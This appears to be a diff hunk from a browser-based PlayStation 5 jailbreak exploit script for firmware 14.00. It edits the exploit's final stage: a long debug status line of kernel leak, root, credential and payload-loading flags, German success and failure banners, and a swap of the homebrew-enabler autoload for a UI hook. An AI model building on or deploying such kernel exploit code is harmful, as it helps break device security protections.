@@ -2428,9 +2428,10 @@ function poc_done() {
       const err = p756ReadErrno(v, q);
       if (R === P756_ROUNDS - 1) {
         p756Sync('P756$', `leak=${q.leak}|slide=0x${q.slide.toString(16)}|ready=${q.exploitReady ? 1 : 0}|hit=${q.hitFd}|rootOk=${q.rootOk ? 1 : 0}|pid=${q.pid}|dmap=0x${q.dmapBase.toString(16)}|alias=0x${q.dmapAlias.toString(16)}|pageOk=${q.pageOk ? 1 : 0}|aliasOk=${q.aliasOk ? 1 : 0}|verifyOk=${q.verifyOk ? 1 : 0}|rootFinal=${q.dbgRootFinal ? 1 : 0}|cleanup=${q.cleanupCur}|rangeEnd=${q.cleanupEnd}|testOk=${q.testOk ? 1 : 0}|copyOk=${q.pageCopyOk ? 1 : 0}|gpuDirect=${q.gpuDirectOk ? 1 : 0}|liveCred=0x${q.liveCred.toString(16)}|jitBits=${q.jitBitsOk ? 1 : 0}|jxOk=${q.jxOk ? 1 : 0}|elfOk=${q.elfOk ? 1 : 0}|elfSrc=${q.elfSrc}|elfErr=${q.elfErr}|elfLoads=${q.elfLoads}|elfRela=${q.elfRela}|elfSym=${q.elfSym}|elfUnres=${q.elfUnresolved}|chunksOk=${q.jxChunksOk}|imageOk=${q.jxImageOk ? 1 : 0}|rxWr=${q.rxWr}|bssEndOk=${q.bssEndOk ? 1 : 0}|stubOk=${q.stubOk ? 1 : 0}|dlOk=${q.dlOk ? 1 : 0}|dlOut=0x${q.dlOut.toString(16)}|entryOut=${q.entryOut}|entryOk=${q.jxEntryOk ? 1 : 0}|kpM=${q.kpMaster}|kpV=${q.kpVictim}|kpP=${q.kpPipe0},${q.kpPipe1}|kpipe=0x${q.kpPipeFile.toString(16)}|kdata=0x${q.kpKdata.toString(16)}|jxOff=0x${q.jxOff.toString(16)}|res=${q.resMode}|resOk=${q.resOk ? 1 : 0}|resCnt=${q.resCount}|jxRet=0x${q.jxRet.toString(16)}|jxRetOk=${q.jxRetOk ? 1 : 0}|jxPidOk=${q.jxPidOk ? 1 : 0}|jxNotifyOk=${q.jxNotifyOk ? 1 : 0}|jxSumOk=${q.jxSumOk ? 1 : 0}|jxRelocOk=${q.jxRelocOk ? 1 : 0}|jxMallocOk=${q.jxMallocOk ? 1 : 0}|jxStrlenOk=${q.jxStrlenOk ? 1 : 0}|jxMem=0x${q.jxMem.toString(16)}|phase=${q.phase}|err=${err}`);
-        if (q.exploitReady && q.dbgRootFinal && q.jxOk && (q.verifyOk || q.jxEntryOk)) { p756Banner('7/7', "ERFOLG - Exploit abgeschlossen. HEN wird geladen ... (User's Guide offen lassen)"); p756OkBg(); } else p756Retry('Exploit fehlgeschlagen.');
+        if (q.exploitReady && q.dbgRootFinal && q.jxOk) { p756Banner('7/7', "ERFOLG - Exploit abgeschlossen. HEN auswaehlen ... (User's Guide offen lassen)"); p756OkBg(); } else p756Retry('Exploit fehlgeschlagen.');
         if (q.exploitReady && q.verifyOk && q.dbgRootFinal && q.jxOk) {
-          try { p756HenAutoload(); } catch (e) {}
+          globalThis.PS5_PROBE_SUCCESS = true;
+          try { if (typeof globalThis.henUiShow === 'function') globalThis.henUiShow({ pid: q.pid, firmware: '14.00' }); } catch (e) {}
         }
         return true;
       }
